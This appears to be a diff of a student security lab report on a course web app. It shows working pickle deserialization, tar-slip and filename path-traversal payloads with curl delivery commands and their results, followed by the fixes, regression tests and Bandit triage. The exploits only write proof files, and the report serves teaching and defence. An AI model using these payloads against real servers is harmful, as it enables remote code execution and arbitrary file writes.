@@ -1,185 +1,170 @@
-# Lab 7 — Deserialization & Filesystem Attacks: Evidence
+# Lab 7: Deserialization and filesystem attacks
 
-Lecture 7 attacks (Assignment 4), reproduced against the seeded GroupPay app.
-All three attacks were executed live against the server and verified by their
-side effects on disk.
+Three attacks on GroupPay, run locally against two versions:
 
-- Runtime: Python 3.9.6, FastAPI 0.128.8, uvicorn 0.39.0
-- Server: `uvicorn app.main:app --port 8007` (cwd = `project/`)
-- The pickup of relative paths (`uploads/`, `grouppay.db`) depends on cwd — see
-  the `../`-count note under Attacks 2 and 3.
+- **Starter** (commit `4d3d126`) in a throwaway container: Python 3.9.6, FastAPI 0.128.8,
+  uvicorn 0.39.0
+- **Before the fix** (commit `10f8cdd`, after Tasks 5 and 6): Python 3.15.2
 
-## Setup
+None of the requests needs a token.
 
-```bash
-cd project/
-python3 -m venv .venv
-.venv/bin/pip install -r requirements.txt
-.venv/bin/uvicorn app.main:app --port 8007
-curl -s http://localhost:8007/health
-# -> {"status":"ok"}
-```
+| Attack | Starter, 3.9.6 | Before the fix, 3.15 | Fixed |
+|---|---|---|---|
+| 1. Pickle | **code executed** (200) | **code executed** (200) | 422, nothing executed |
+| 2. Tar slip, normal tar | **file escaped** (200) | 422 | 422 |
+| 2. Tar slip, tar disguised as PDF | **file escaped** (200) | reached `extractall`, only Python's filter stopped it (500) | 422 |
+| 3. Filename traversal, text file | **file escaped** (200) | 422 | 422 |
+| 3. Filename traversal, PNG header | **file escaped** (200) | **file escaped** (200) | 200, stored under a server-generated name |
 
----
+How many `../` are needed depends on the server's working directory. The payloads below use
+six, which is enough to reach `/` from the project directory.
 
-## Attack 1 — Insecure deserialization (pickle RCE)
+## Attack 1: pickle runs code
 
-**Target:** `POST /api/reports/import` — `app/routers/reporting.py:21`
+**Target:** `POST /api/reports/import`, which called `pickle.loads(data)` on the request body.
 
 ```python
-report = pickle.loads(data)
-```
+import pickle
 
-`current_user(authorization)` on the line above discards its result, so the
-route requires **no token at all** — an anonymous caller reaches
-`pickle.loads` on attacker-controlled bytes.
-
-### Payload
-
-```python
-import os, pickle
-
-class RCE:
+class Proof:
     def __reduce__(self):
-        return (os.system, ('echo HACKED-L7 > /tmp/pwned',))
+        # Writes the proof file, then returns the dictionary the handler expects
+        code = "(open('/tmp/grouppay-lab7-proof', 'w').write('executed'), {'expenses': []})[1]"
+        return (eval, (code,))
 
-evil = pickle.dumps(RCE(), protocol=0)   # ASCII-only -> survives URL encoding
-open('evil.pkl', 'wb').write(evil)
+open("evil.pkl", "wb").write(pickle.dumps(Proof()))
 ```
-
-Why `protocol=0`: the endpoint declares `data: bytes`, which FastAPI binds to a
-**query parameter** (there is no `Body(...)` annotation), so the payload must
-ride in the URL. Higher protocols emit raw non-ASCII bytes that get corrupted
-by the str->bytes round trip; protocol 0 emits pure ASCII and arrives
-byte-identical.
-
-### Delivery
-
-```python
-import urllib.parse, urllib.request
-
-payload = open('evil.pkl', 'rb').read().decode('ascii')
-url = 'http://localhost:8007/api/reports/import?' + urllib.parse.urlencode({'data': payload})
-try:
-    urllib.request.urlopen(urllib.request.Request(url, method='POST'))
-except Exception as e:
-    print(e)   # expect HTTPError: HTTP Error 500
-```
-
-### Observed result
-
-```
-HTTPError: HTTP Error 500: Internal Server Error     <- expected, see below
-
-$ cat /tmp/pwned
-HACKED-L7                                            <- server executed our command
-```
-
-The 500 is the tell, not a failure: `os.system(...)` runs *during*
-`pickle.loads()` (via `__reduce__`), and only afterwards does the handler
-crash on the unpickled value. The command has already executed with the
-server's privileges — arbitrary command substitution makes this full RCE.
-
-(A raw-body POST, as the early version of the demo suggested, returns 422:
-`{"detail":[{"loc":["query","data"],"msg":"Field required"}]}` — proof the
-parameter binding is the query string.)
-
----
-
-## Attack 2 — Tar-slip (`tarfile.extractall` directory traversal)
-
-**Target:** `POST /api/groups/{group_id}/receipt` — `app/routers/expenses.py:60-63`
-
-```python
-if file.filename.endswith(".tar"):
-    with tarfile.open(path) as tar:
-        tar.extractall(UPLOAD_DIR)
-```
-
-On Python 3.9, `extractall` follows member names blindly, including `..`
-(Python >= 3.12 rejects them by default via extraction filters — CVE-2007-4559
-remediation). The endpoint performs no authentication.
-
-### Payload
-
-```python
-import tarfile, io
-
-data = b'tar-slip-ok\n'
-info = tarfile.TarInfo(name='../../../../../../tmp/pwned.txt')  # walks out of uploads/
-info.size = len(data)
-with tarfile.open('evil.tar', 'w') as t:
-    t.addfile(info, io.BytesIO(data))
-```
-
-### Delivery
 
 ```bash
-curl -s -X POST http://localhost:8007/api/groups/1/receipt \
-  -F "file=@evil.tar;filename=receipt.tar"
+curl -X POST localhost:8007/api/reports/import \
+  -H "Content-Type: application/octet-stream" --data-binary @evil.pkl
 ```
 
-### Observed result
-
-```
-{"stored":"uploads/receipt.tar"}       <- the archive itself is stored
-
-$ cat /tmp/pwned.txt
-tar-slip-ok                            <- extractall wrote OUTSIDE uploads/
+```text
+{"imported_rows":0}                 HTTP 200
+$ cat /tmp/grouppay-lab7-proof
+executed
 ```
 
-> **`../`-count note:** how many `..` a member name needs depends on the
-> server's cwd. Here uvicorn runs with cwd = `project/`, and `UPLOAD_DIR` is
-> relative (`uploads/` lives inside it), so it takes **six** `..` to reach the
-> filesystem root. On Python 3.9 an absolute member name (`/tmp/pwned.txt`)
-> works too and is cwd-independent.
+`__reduce__` tells pickle which function to call to rebuild the object, and `pickle.loads`
+calls it. The code runs during loading, so checking the result afterwards is too late. The
+response is a normal 200, so nothing looks wrong from the outside.
 
----
+**Fix:** the endpoint accepts only JSON that matches `ReportIn` in `app/models.py`. Parsing JSON
+produces data and never calls functions. The body is limited to 1 MB (413) and 500 rows, and
+every row is checked like `POST /expenses` (422). The import still only counts the rows.
+Storing them and checking group membership is open (R-22, R-08).
 
-## Attack 3 — Filename path traversal (receipt upload)
+## Attack 2: tar slip
 
-**Target:** `POST /api/groups/{group_id}/receipt` — `app/routers/expenses.py:57`
+**Target:** `POST /api/groups/{group_id}/receipt`, which unpacked `.tar` uploads with
+`extractall`.
 
 ```python
-path = os.path.join(UPLOAD_DIR, file.filename)
-with open(path, "wb") as f:
-    f.write(file.file.read())
+import io, tarfile
+
+with tarfile.open("evil.tar", "w") as tar:
+    for name in ("%PDF-ok.txt", "../../../../../../tmp/grouppay-tarslip-proof"):
+        info = tarfile.TarInfo(name)
+        info.size = 7
+        tar.addfile(info, io.BytesIO(b"escaped"))
 ```
-
-`os.path.join` performs no sanitization: a filename starting with `../`
-escapes `uploads/` (and an absolute path is returned verbatim, discarding
-`UPLOAD_DIR` entirely). No `current_user` call on this route either.
-
-### Delivery
 
 ```bash
-echo 'trav-ok' > innocent.txt
-curl -s -X POST http://localhost:8007/api/groups/1/receipt \
-  -F "file=@innocent.txt;filename=../../../../../../tmp/l7_traversal.txt"
+curl -X POST localhost:8007/api/groups/1/receipt -F "file=@evil.tar;filename=receipt.tar"
 ```
 
-### Observed result
-
-```
-{"stored":"uploads/../../../../../../tmp/l7_traversal.txt"}
-                                     <- API echoes the traversal path back
-
-$ cat /tmp/l7_traversal.txt
-trav-ok                              <- file written outside uploads/
+```text
+{"stored":"uploads/receipt.tar"}    HTTP 200 (Python 3.9.6)
+$ cat /tmp/grouppay-tarslip-proof
+escaped
 ```
 
-Same six-`..` cwd note as Attack 2. Skipping the `.tar` extension means no
-archive handling is involved — the traversal comes purely from the filename.
+Python 3.9.6 follows `../` in member names. Newer versions refuse, which on 3.15 gave
+`OutsideDestinationError` and a 500.
 
----
+The first member's name matters. A tar file starts with that name, so `%PDF-ok.txt` makes the
+archive look like a PDF and passed our magic-byte check from Task 5. From there, only the Python
+version prevented the escape.
 
-## Root-cause map
+**Policy: archives are rejected, and the extraction code is gone.** An image is one file that we
+store without interpreting it. An archive is a set of instructions to create many files, so
+unpacking it safely needs extra checks:
 
-| # | Vulnerability | File:line | Root cause | Lecture fix |
-|---|---|---|---|---|
-| 1 | Pickle RCE | `app/routers/reporting.py:21` | `pickle.loads` on untrusted bytes executes constructors embedded in the data | JSON interchange + size limit (slide 13) |
-| 2 | Tar-slip | `app/routers/expenses.py:60-63` | `extractall` trusts member names (`..`, absolute) | Reject archives entirely (slide 20) |
-| 3 | Path traversal | `app/routers/expenses.py:57` | client-controlled path joined without sanitization | `basename` + extension allowlist + server-chosen name (slide 20) |
+- member names: `../` and absolute paths
+- symlinks, hard links and device files
+- number of files and total unpacked size (a small archive can expand to gigabytes)
+- the type of every file inside
 
-Fixes are applied in a follow-up PR; regression tests for all three live in
-`tests/`.
+A receipt is a single image or PDF, so users gain nothing from this. If archives are ever
+needed: unpack into a new, empty directory with `filter="data"`, limit count and size, and check
+every extracted file like a normal upload.
+
+The upload check now also looks for the tar signature. Other disguises, such as a PDF with a zip
+appended, would still be stored, but nothing in the app unpacks them.
+
+## Attack 3: filename traversal
+
+**Target:** the same endpoint, which stored files at `os.path.join(UPLOAD_DIR, file.filename)`.
+
+```bash
+printf '\x89PNG\r\n\x1a\ntrav-ok' > proof.png
+curl -X POST localhost:8007/api/groups/1/receipt \
+  -F "file=@proof.png;filename=../../../../../../tmp/grouppay-traversal-proof"
+```
+
+```text
+{"stored":"uploads/../../../../../../tmp/grouppay-traversal-proof"}    HTTP 200
+$ ls /tmp/grouppay-traversal-proof
+/tmp/grouppay-traversal-proof
+```
+
+`os.path.join` does not clean the filename. `../` climbs out of `uploads/`, and an absolute
+filename replaces `uploads/` completely. The Task 5 type check did not help, because the content
+can start with a valid PNG header.
+
+**Fix:** the server generates the name (a UUID) and takes the extension from the detected type.
+The client's filename is not used at all, so there is nothing to sanitize. It also means uploads
+cannot overwrite each other.
+
+## Regression tests
+
+| Attack | Test |
+|---|---|
+| 1. Pickle | `tests/test_report_import.py::test_pickle_rejected_and_not_executed` (all pickle protocols) |
+| 2. Tar slip | `tests/test_receipts.py::test_archive_rejected_and_not_unpacked` (normal and disguised) |
+| 3. Traversal | `tests/test_receipts.py::test_client_filename_never_used` |
+
+The pickle, disguised tar and traversal tests failed on the old code. The normal tar cases already
+passed there, because of the Task 5 type check.
+
+## Bandit
+
+```bash
+bandit -r app/
+```
+
+Bandit 1.9.4 reported 8 findings before the fixes and 5 after.
+
+| Finding | Location | Severity | Triage |
+|---|---|---|---|
+| B301 `pickle.loads` | `reporting.py` | Medium | **Fixed.** Real, proven by attack 1 |
+| B403 `import pickle` | `reporting.py` | Low | **Fixed** together with B301 |
+| B202 `extractall` | `expenses.py` | High | **Fixed.** Real, proven by attack 2 |
+| B324 MD5 | `security.py:14` | High | **Real, open.** Unsalted MD5 for passwords is quick to crack. Argon2id follows in Task 10 (T-05, R-04). `usedforsecurity=False` would only hide it |
+| B113 no timeout | `expenses.py:36` | Medium | **Real, open.** A hanging FX service blocks a worker (T-27, R-23) |
+| B105 `JWT_SECRET` | `config.py:9` | Low | **Real, open, and worse than "Low".** Anyone who reads the repo can sign a token for any user. Tasks 10 and 13 (T-02) |
+| B105 `DB_PASSWORD` | `config.py:4` | Low | **Real, open.** Not used yet, but it does not belong in git. Task 13 (T-30) |
+| B105 `AWS_SECRET_ACCESS_KEY` | `config.py:19` | Low | **Open.** A placeholder for teaching, but the pattern is real. Task 13 (T-30) |
+
+**What Bandit missed:** it never reported the filename traversal, and it skipped
+`AWS_ACCESS_KEY_ID` and `RECEIPT_BACKUP_API_KEY`. A clean Bandit run does not mean the code is
+secure.
+
+**CI:** the `bandit` job prints the full report and then fails on any finding that is not in
+`.bandit-baseline.json`. The baseline contains the 5 open findings above. A green job means
+"nothing new", not "no findings". Whoever fixes a finding also removes it from the baseline:
+
+```bash
+bandit -r app -f json -o .bandit-baseline.json
+```
